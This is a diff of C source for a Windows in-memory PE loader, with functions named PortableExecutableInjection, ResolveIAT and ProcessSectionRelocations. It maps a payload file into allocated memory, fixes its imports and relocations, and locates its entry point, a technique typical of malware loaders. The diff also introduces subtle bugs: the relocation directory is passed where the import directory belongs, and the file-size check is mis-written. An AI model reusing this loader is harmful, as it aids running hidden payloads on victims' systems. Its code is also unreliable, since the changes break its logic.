@@ -2,55 +2,40 @@
 
 BOOL ReadTargetFileW
 (
-	_In_ LPCWSTR PeName,
-	_Out_ LPVOID* lpBuffer
+	_In_ LPCWSTR TargetFile,
+	_Out_ LPVOID* FileBuffer
 )
 {
 
-	HANDLE	hFile				= NULL;
 	BOOL	State				= TRUE;
-	DWORD	lpNumberOfBytesRead = 0;
+
+	HANDLE	FileHandle			= NULL;
 	DWORD	NumberOfBytesRead	= 0;
 
-	if (!PeName || !lpBuffer)
-		return FALSE;
-
-	if (!(hFile = CreateFileW(PeName, GENERIC_READ, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL)) || hFile == INVALID_HANDLE_VALUE)
-	{
+	if ((FileHandle = CreateFileW(TargetFile, GENERIC_READ, 0, NULL, OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL)) == INVALID_HANDLE_VALUE) {
 		PRINT_ERROR("CreateFileA");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("[0x%p] Current File Handle", hFile);
-
-	if (!(NumberOfBytesRead = GetFileSize(hFile, NULL)) || NumberOfBytesRead == INVALID_FILE_SIZE)
-	{
+	if (!(NumberOfBytesRead = GetFileSize(FileHandle, NULL)) == INVALID_FILE_SIZE) {
 		PRINT_ERROR("GetFileSize");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("[%ld] Current File Size", NumberOfBytesRead);
-
-	if (!(*lpBuffer = HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, NumberOfBytesRead)) || *lpBuffer == NULL)
-	{
+	if ((*FileBuffer = HeapAlloc(GetProcessHeap(), HEAP_ZERO_MEMORY, NumberOfBytesRead)) == NULL) {
 		PRINT_ERROR("HeapAlloc");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	INFO("[%ld] Allocated Bytes to Buffer", NumberOfBytesRead);
-
-	if (!ReadFile(hFile, *lpBuffer, NumberOfBytesRead, &lpNumberOfBytesRead, NULL))
-	{
+	if (!ReadFile(FileHandle, *FileBuffer, NumberOfBytesRead, &NumberOfBytesRead, NULL)) {
 		PRINT_ERROR("ReadFile");
 		State = FALSE; goto _END_FUNC;
 	}
 
-	OKAY("Successfully Read File!");
-
 _END_FUNC:
 
-	if (hFile)
-		CloseHandle(hFile);
+	if (FileHandle != NULL && FileHandle != INVALID_HANDLE_VALUE)
+		CloseHandle(FileHandle);
 
 	return State;
 
@@ -85,11 +70,7 @@ BOOL ResolveIAT
 		pFirstThunkData		= C_PTR(U_PTR(ImageBase) + pImageImportDescriptor->FirstThunk);
 		ImportModuleName	= C_PTR(U_PTR(ImageBase) + pImageImportDescriptor->Name);
 
-		INFO("[%d] [%d] Original First Thunk | First Thunk", pImageImportDescriptor->OriginalFirstThunk, pImageImportDescriptor->FirstThunk);
-		INFO("[0x%p] Original First Thunk Address", pOriginalThunkData);
-		INFO("[0x%p] First Thunk Address", pFirstThunkData);
-
-		if (!(ImportModule = LoadLibraryA(ImportModuleName)))
+		if ((ImportModule = LoadLibraryA(ImportModuleName)) == NULL)
 			return FALSE;
 
 		for (; pOriginalThunkData->u1.AddressOfData != 0; ++pOriginalThunkData, ++pFirstThunkData)
@@ -101,22 +82,20 @@ BOOL ResolveIAT
 			if (IMAGE_SNAP_BY_ORDINAL(pOriginalThunkData->u1.Ordinal))
 			{
 
-				if (!(Function = GetProcAddress(ImportModule, (LPCSTR)IMAGE_ORDINAL(pOriginalThunkData->u1.Ordinal))) || Function == NULL)
+				if ((Function = GetProcAddress(ImportModule, (LPCSTR)IMAGE_ORDINAL(pOriginalThunkData->u1.Ordinal))) == NULL)
 					return FALSE;
 
-				if (Function != NULL)
-					pFirstThunkData->u1.Function = (ULONGLONG)Function;
+				pFirstThunkData->u1.Function = (ULONGLONG)Function;
 
 			}
 			else
 			{
 
 				pImageImportByName = C_PTR(U_PTR(ImageBase) + pOriginalThunkData->u1.AddressOfData);
-				if (!(Function = GetProcAddress(ImportModule, pImageImportByName->Name)) || Function == NULL)
+				if ((Function = GetProcAddress(ImportModule, pImageImportByName->Name)) == NULL)
 					return FALSE;
 
-				if (Function != NULL)
-					pFirstThunkData->u1.Function = (ULONGLONG)Function;
+				pFirstThunkData->u1.Function = (ULONGLONG)Function;
 
 			}
 
@@ -128,68 +107,66 @@ BOOL ResolveIAT
 
 }
 
-BOOL RelocSections
+BOOLEAN 
+ProcessSectionRelocations
 (
-	_In_ DWORD RVA,
-	_In_ PVOID ImageBase,
-	_In_ DWORD_PTR Delta
+	_In_	DWORD		RVA,
+	_In_	PVOID		ImageBase,
+	_In_	DWORD_PTR	Delta
 )
 {
 
-	PIMAGE_BASE_RELOCATION	Reloc		= NULL;
-	PBASE_RELOCATION_ENTRY	RelocEntry	= NULL;
-	DWORD					Size		= 0;
+	PIMAGE_BASE_RELOCATION	Reloc = NULL;
+	PBASE_RELOCATION_ENTRY	RelocEntry = NULL;
+	DWORD					Size = 0;
 
-	if (RVA)
+	Reloc = (PIMAGE_BASE_RELOCATION)((PBYTE)ImageBase + RVA);
+
+	while (Reloc->VirtualAddress != 0)
 	{
-		Reloc = (PIMAGE_BASE_RELOCATION)((PBYTE)ImageBase + RVA);
 
-		while (Reloc->VirtualAddress)
+		Size = (Reloc->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
+		RelocEntry = (PBASE_RELOCATION_ENTRY)(Reloc + 1);
+
+		for (DWORD i = 0; i < Size; i++)
 		{
 
-			Size = (Reloc->SizeOfBlock - sizeof(IMAGE_BASE_RELOCATION)) / sizeof(WORD);
-			RelocEntry = (PBASE_RELOCATION_ENTRY)(Reloc + 1);
-
-			for (DWORD i = 0; i < Size; i++)
+			switch (RelocEntry[i].Type)
 			{
-
-				if (RelocEntry[i].Type == IMAGE_REL_BASED_DIR64)
-				{
-					ULONGLONG* PatchedAddress = (ULONGLONG*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
-					*PatchedAddress += (ULONGLONG)Delta;
-				}
-
-				else if (RelocEntry[i].Type == IMAGE_REL_BASED_HIGHLOW)
-				{
-					DWORD* PatchedAddress = (DWORD*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
-					*PatchedAddress += (DWORD)Delta;
-				}
-
-				else if (RelocEntry[i].Type == IMAGE_REL_BASED_HIGH)
-				{
-					WORD* PatchedAddress = (WORD*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
-					*PatchedAddress += HIWORD(Delta);
-				}
-
-				else if (RelocEntry[i].Type == IMAGE_REL_BASED_LOW)
-				{
-					WORD* PatchedAddress = (WORD*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
-					*PatchedAddress += LOWORD(Delta);
-				}
-
-				else if (RelocEntry[i].Type == IMAGE_REL_BASED_ABSOLUTE)
-				{
-					break;
-				}
-
+			case IMAGE_REL_BASED_DIR64:
+			{
+				ULONGLONG* PatchedAddress = (ULONGLONG*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
+				*PatchedAddress += (ULONGLONG)Delta;
+				break;
 			}
-			Reloc = (PIMAGE_BASE_RELOCATION)((PBYTE)Reloc + Reloc->SizeOfBlock);
+			case IMAGE_REL_BASED_HIGHLOW:
+			{
+				DWORD* PatchedAddress = (DWORD*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
+				*PatchedAddress += (DWORD)Delta;
+				break;
+			}
+			case IMAGE_REL_BASED_HIGH:
+			{
+				WORD* PatchedAddress = (WORD*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
+				*PatchedAddress += HIWORD(Delta);
+				break;
+			}
+			case IMAGE_REL_BASED_LOW:
+			{
+				WORD* PatchedAddress = (WORD*)((PBYTE)ImageBase + Reloc->VirtualAddress + RelocEntry[i].Offset);
+				*PatchedAddress += LOWORD(Delta);
+				break;
+			}
+			case IMAGE_REL_BASED_ABSOLUTE:
+				continue;
+			}
 
 		}
+		Reloc = (PIMAGE_BASE_RELOCATION)((PBYTE)Reloc + Reloc->SizeOfBlock);
 
 	}
 
-	return TRUE;
+	return ((Reloc != NULL)) ? TRUE : FALSE;
 
 }
 
@@ -251,54 +228,47 @@ BOOLEAN PortableExecutableInjection
 {
 
 	PIMAGE_NT_HEADERS64		pImageNtHeader			= NULL;
-	DWORD_PTR				Delta					= 0;
+	PIMAGE_SECTION_HEADER	pImageSectionHeader		= NULL;
+	PIMAGE_DATA_DIRECTORY   pImageEntryBaseReloc	= NULL;
+
 	PVOID					ImageBase				= NULL;
 	PVOID					EntryPoint				= NULL;
 	MAIN					pMain					= NULL;
-	Win32					PortableExecutableApi	= { 0 };
+
+	DWORD_PTR				Delta					= 0;
 	DWORD					RelocRva				= 0;
 
-	pImageNtHeader = (PIMAGE_NT_HEADERS64)(U_PTR(TargetPayloadBuffer) + ((PIMAGE_DOS_HEADER)TargetPayloadBuffer)->e_lfanew);
-	if (pImageNtHeader->Signature != IMAGE_NT_SIGNATURE)
-		return FALSE;
+	pImageNtHeader					= (PIMAGE_NT_HEADERS64)(U_PTR(TargetPayloadBuffer) + ((PIMAGE_DOS_HEADER)TargetPayloadBuffer)->e_lfanew);
+	pImageSectionHeader				= IMAGE_FIRST_SECTION(pImageNtHeader);
+	pImageEntryBaseReloc			= &pImageNtHeader->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
 
-	PortableExecutableApi.PeHeaders.pImgNtHdrs				= pImageNtHeader;
-	PortableExecutableApi.PeHeaders.pImgSecHdr				= IMAGE_FIRST_SECTION(PortableExecutableApi.PeHeaders.pImgNtHdrs);
-
-	PortableExecutableApi.PeHeaders.pEntryImportDataDir		= &PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_IMPORT];
-	PortableExecutableApi.PeHeaders.pEntryExportDataDir		= &PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT];
-	PortableExecutableApi.PeHeaders.pEntryBaseRelocDataDir	= &PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_BASERELOC];
-	PortableExecutableApi.PeHeaders.pEntryExceptionDataDir	= &PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION];
-	PortableExecutableApi.PeHeaders.pEntryTLSDataDir		= &PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_TLS];
-
-	if (!(ImageBase = VirtualAlloc(NULL, PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.SizeOfImage, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)) || ImageBase == NULL)
+	if ((ImageBase = VirtualAlloc(NULL, pImageNtHeader->OptionalHeader.SizeOfImage, (MEM_COMMIT | MEM_RESERVE), PAGE_READWRITE)) == NULL)
 	{
 		PRINT_ERROR("VirtualAlloc");
-		return FALSE; // no point of continuing
+		return FALSE;
 	}
 
 	INFO("[0x%p] Base Address", ImageBase);
-	INFO("[%d] Size of Image", PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.SizeOfImage);
 
-	for (DWORD i = 0; i < PortableExecutableApi.PeHeaders.pImgNtHdrs->FileHeader.NumberOfSections; i++)
+	for (DWORD i = 0; i < pImageNtHeader->FileHeader.NumberOfSections; i++)
 	{
 
-		if (PortableExecutableApi.PeHeaders.pImgSecHdr[i].SizeOfRawData == 0)
+		if (pImageSectionHeader[i].SizeOfRawData == 0)
 			continue;
 
 		memcpy
 		(
-			C_PTR((U_PTR(ImageBase) + PortableExecutableApi.PeHeaders.pImgSecHdr[i].VirtualAddress)),
-			C_PTR((U_PTR(TargetPayloadBuffer) + PortableExecutableApi.PeHeaders.pImgSecHdr[i].PointerToRawData)),
-			PortableExecutableApi.PeHeaders.pImgSecHdr[i].SizeOfRawData
+			C_PTR((U_PTR(ImageBase) + pImageSectionHeader[i].VirtualAddress)),
+			C_PTR((U_PTR(TargetPayloadBuffer) + pImageSectionHeader[i].PointerToRawData)),
+			pImageSectionHeader[i].SizeOfRawData
 		);
 
 	}
 
-	Delta		= (U_PTR(ImageBase) - PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.ImageBase);
-	RelocRva	= PortableExecutableApi.PeHeaders.pEntryBaseRelocDataDir->VirtualAddress;
+	Delta		= (U_PTR(ImageBase) - pImageNtHeader->OptionalHeader.ImageBase);
+	RelocRva	= pImageEntryBaseReloc->VirtualAddress;
 
-	if (!ResolveIAT(ImageBase, PortableExecutableApi.PeHeaders.pEntryImportDataDir))
+	if (!ResolveIAT(ImageBase, pImageEntryBaseReloc))
 	{
 		PRINT_ERROR("ResolveIAT");
 		return FALSE;
@@ -306,7 +276,7 @@ BOOLEAN PortableExecutableInjection
 
 	INFO("Import Address/Lookup Table Resolved Successfully!");
 
-	if (!RelocSections(RelocRva, ImageBase, Delta))
+	if (!ProcessSectionRelocations(RelocRva, ImageBase, Delta))
 	{
 		PRINT_ERROR("RelocSections");
 		return FALSE;
@@ -314,7 +284,7 @@ BOOLEAN PortableExecutableInjection
 
 	INFO("Address Relocations Successfull!");
 
-	if (!ChangeMemoryProtection(ImageBase, PortableExecutableApi.PeHeaders.pImgNtHdrs))
+	if (!ChangeMemoryProtection(ImageBase, pImageNtHeader))
 	{
 		PRINT_ERROR("ChangeMemoryProtection");
 		return FALSE;
@@ -322,7 +292,7 @@ BOOLEAN PortableExecutableInjection
 
 	INFO("Memory Protections Changed!");
 
-	EntryPoint = C_PTR((U_PTR(ImageBase) + PortableExecutableApi.PeHeaders.pImgNtHdrs->OptionalHeader.AddressOfEntryPoint));
+	EntryPoint = C_PTR((U_PTR(ImageBase) + pImageNtHeader->OptionalHeader.AddressOfEntryPoint));
 	if (!EntryPoint)
 		return FALSE;
 
